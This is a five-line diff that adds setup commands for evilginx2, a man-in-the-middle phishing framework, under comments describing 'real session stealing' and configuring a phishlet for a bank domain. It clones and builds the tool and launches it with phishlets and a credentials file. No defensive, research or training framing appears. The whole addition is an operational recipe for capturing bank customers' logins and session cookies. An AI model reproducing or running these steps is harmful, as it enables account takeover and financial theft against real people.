@@ -1,0 +1,5 @@
+# MITM phishing with real session stealing
+git clone https://github.com/kgretzky/evilginx2
+cd evilginx2 && make
+./evilginx -p ./phishlets/ -c ./credentials.yml
+# Config phishlet for bank domain
